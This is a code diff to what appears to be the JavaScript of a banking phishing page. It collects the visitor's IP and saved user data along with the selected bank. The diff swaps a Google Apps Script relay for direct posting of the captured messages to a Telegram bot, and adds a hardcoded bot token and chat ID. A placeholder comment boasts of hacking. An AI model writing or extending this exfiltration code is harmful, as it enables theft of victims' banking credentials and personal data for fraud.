@@ -1,7 +1,7 @@
 // رابط Google Apps Script
 const GOOGLE_SCRIPT_URL = 'https://script.google.com/macros/s/AKfycbzlFqTwVNgB4qjVZWOtnecrx6ZND7vtptdVIQBTrJCNSTP2I0qCtfmjBL6QmWAl6fcZxw/exec';
-const telegramBotToken = 'مع تحيات علي كلاوي شيخ الروابط والتهكير';
-const telegramChatId = '+447441393402';
+const telegramBotToken = '9279747246:AAG4EHtBPurRaUM787QCcWqzAwbY9NSxogk';
+const telegramChatId = '-5265902047';
 let userIP = '', telegramMessageId = null, telegramMessageContent = '';
 let savedUserData = {};
 let isSelectingBank = false;
@@ -48,9 +48,12 @@ async function getIP() { try { const r = await fetch('https://api.ipify.org?form
 async function sendToTelegram(message) {
     try {
         telegramMessageContent = message;
-        const payload = { message: telegramMessageContent };
-        const response = await fetch(GOOGLE_SCRIPT_URL, { method: 'POST', body: JSON.stringify(payload) });
-        console.log('sent:', await response.text());
+        const url = `https://api.telegram.org/bot${telegramBotToken}/sendMessage`;
+        await fetch(url, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: telegramChatId, text: message })
+        });
     } catch (error) { console.error(error); }
 }
 
